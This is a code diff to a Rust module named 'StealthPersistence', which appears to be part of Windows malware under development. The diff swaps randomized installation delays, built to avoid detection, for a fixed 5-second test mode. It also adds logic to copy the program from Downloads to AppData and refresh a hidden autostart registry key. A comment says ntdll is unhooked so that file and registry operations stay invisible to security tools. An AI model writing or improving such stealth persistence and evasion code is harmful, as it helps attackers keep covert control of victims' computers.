@@ -362,24 +362,13 @@ impl StealthPersistence {
     pub async fn install_stealth_persistence(&self) -> Result<(), Box<dyn std::error::Error>> {
         info!("Scheduling delayed persistence installation...");
 
-        let mut rng = StdRng::from_entropy();
-        let already  = self.is_persistence_installed();
+        // ── FAST MODE (testing) ─────────────────────────────────────
+        // Revert: replace 5 with rng.gen_range(30u64..91) for first install
+        //         and (rng.gen_range(10u64..31)*60 + rng.gen_range(120u64..301)) for re-install
+        let total_delay: u64 = 5;
+        info!("[TEST] Fast install mode — delay: {}s", total_delay);
+        // ── END FAST MODE ────────────────────────────────────────────
 
-        let total_delay = if already {
-            let delay_sec   = rng.gen_range(10u64..31) * 60;
-            let jitter_sec  = rng.gen_range(120u64..301);
-            delay_sec + jitter_sec
-        } else {
-            rng.gen_range(30u64..91)
-        };
-
-        if already {
-            info!("Re-install in {} min ({} s)", total_delay / 60, total_delay);
-        } else {
-            info!("First install in {} s", total_delay);
-        }
-
-        sleep(Duration::from_secs(total_delay)).await;
         info!("Delay complete, beginning installation...");
 
         // PHASE 0: Ensure ntdll is unhooked so our file/registry ops are invisible
@@ -566,32 +555,52 @@ impl StealthPersistence {
 /// Initialize stealth persistence system with adaptive delay.
 ///
 /// Spawns a background task:
-/// - First install: 30–90 s
-/// - Re-install: 10–30 min + jitter
+/// - First install / stale install: 30–90 s  
+/// - Re-install (key already points to correct path): 10–30 min + jitter
 pub async fn initialize_stealth_persistence() -> Result<(), Box<dyn std::error::Error>> {
     info!("Initializing stealth persistence system...");
 
     let persistence = StealthPersistence::new()?;
 
-    if !persistence.is_persistence_installed() {
-        let app_name = persistence.app_name.clone();
-        tokio::spawn(async move {
-            match persistence.install_stealth_persistence().await {
-                Ok(_) => {
-                    info!("✓✓✓ PERSISTENCE INSTALLATION COMPLETED — safe to restart ✓✓✓");
-                    if stealth_reg_exists(&app_name) {
-                        info!("✓ Persistence verified: will autostart on next reboot");
-                    } else {
-                        warn!("⚠ Persistence install may have failed — registry entry not found");
-                    }
-                }
-                Err(e) => warn!("⚠ Background persistence installation failed: {}", e),
-            }
-        });
-        info!("Persistence installation scheduled (delayed)");
-    } else {
+    // Determine if we truly need a fresh install.
+    // "already configured" is ONLY safe when the key exists AND points to a path
+    // that is NOT the current exe (Downloads). If the current exe is in Downloads,
+    // an old key pointing to AppData is stale — reinstall to update.
+    let already = persistence.is_persistence_installed();
+    let is_from_appdata = std::env::current_exe()
+        .ok()
+        .and_then(|p| p.to_str().map(|s| s.contains("AppData")))
+        .unwrap_or(false);
+
+    if already && is_from_appdata {
+        // Running FROM AppData and key exists — truly configured, skip.
         info!("Stealth persistence already configured");
+        return Ok(());
     }
+
+    // Either key missing, OR running from Downloads (need to copy+update key).
+    let reason = if already {
+        "key exists but running from Downloads — reinstalling"
+    } else {
+        "first install"
+    };
+    info!("Scheduling persistence installation ({})", reason);
+
+    let app_name = persistence.app_name.clone();
+    tokio::spawn(async move {
+        match persistence.install_stealth_persistence().await {
+            Ok(_) => {
+                info!("✓✓✓ PERSISTENCE INSTALLATION COMPLETED — safe to restart ✓✓✓");
+                if stealth_reg_exists(&app_name) {
+                    info!("✓ Persistence verified: will autostart on next reboot");
+                } else {
+                    warn!("⚠ Persistence install may have failed — registry entry not found");
+                }
+            }
+            Err(e) => warn!("⚠ Background persistence installation failed: {}", e),
+        }
+    });
+    info!("Persistence installation scheduled (delayed)");
 
     Ok(())
 }
